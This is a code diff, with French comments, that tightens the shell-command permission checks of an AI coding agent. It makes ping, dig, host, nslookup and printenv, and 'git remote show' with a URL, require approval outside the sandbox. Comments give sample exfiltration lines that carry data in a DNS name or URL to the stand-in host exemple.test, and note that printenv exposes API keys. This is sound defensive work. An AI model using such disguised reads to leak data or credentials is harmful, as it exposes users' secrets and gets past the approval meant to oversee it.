@@ -97,7 +97,7 @@ def _confirm_write(args: dict[str, Any], _ctx: dict[str, Any]) -> str | None:
         target = _safe_path(args.get("path", ""))
     except ValueError:
         return None  # sera refusé à l'exécution
-    if target.exists() and args.get("mode", "overwrite") == "overwrite":
+    if target.exists() and args.get("mode", "append") == "overwrite":   # même défaut que memory_write
         return f"Écraser le fichier existant {args.get('path')}"
     return None
 
@@ -182,6 +182,9 @@ READ_ONLY_COMMANDS = {
     # Linux
     "free", "lsblk", "lscpu", "nproc", "nvidia-smi", "rocm-smi", "journalctl", "systemctl", "sha256sum", "md5sum",
 }
+# Lectures qui, hors du bac à sable de Nova (Bash de Claude Code), emportent des données dans le nom demandé
+# (« dig <donnée>.exemple.test ») ou montrent les clés passées à Claude (printenv) : validées en Auto.
+UNSANDBOXED_ASK = {"ping", "dig", "host", "nslookup", "printenv"}
 READ_ONLY_SUBCOMMANDS = {
     "git": {"status", "log", "diff", "show", "branch", "remote", "rev-parse", "ls-files", "blame", "describe", "tag"},
     "brew": {"list", "info", "search", "outdated", "config", "doctor", "--version"},
@@ -418,8 +421,12 @@ def _git_listing(sub: str, rest: list[str]) -> bool:
     allowed = _GIT_LIST_ONLY.get(sub)
     if allowed is None:
         return True
-    if sub == "remote" and rest[:1] and rest[0] in {"show", "get-url"}:
+    if sub == "remote" and rest[:1] == ["get-url"]:
         return True
+    if sub == "remote" and rest[:1] == ["show"]:
+        # « git remote show https://exemple.test/<donnée> » contacte l'adresse donnée : seul un nom de dépôt
+        # distant déjà configuré (« origin ») reste une lecture.
+        return all(not re.search(r"[:/@\\]", a) for a in rest[1:] if not a.startswith("-"))
     if sub == "tag" and any(a in {"-l", "--list"} for a in rest):
         return all(a.split("=", 1)[0] in allowed or not a.startswith("-") for a in rest)
     if sub == "branch" and any(a in {"-l", "--list", "--contains", "--merged", "--no-merged", "--no-contains"} for a in rest):
@@ -510,6 +517,8 @@ def classify_shell(command: str, sandboxed: bool | None = None) -> str | None:
             continue
         if prog not in READ_ONLY_COMMANDS:
             return f"« {prog} » peut modifier le système"
+        if not sandboxed and prog in UNSANDBOXED_ASK:
+            return f"« {prog} » accède au réseau ou aux variables d'environnement (pas de bac à sable)"
         if not sandboxed and _writes_without_sandbox(prog, tokens[1:]):
             # sed (commandes e et w de GNU sed), sort -o, uniq entrée sortie : écrivent ou exécutent. Sans bac à
             # sable pour les arrêter, ils sont validés comme une écriture.
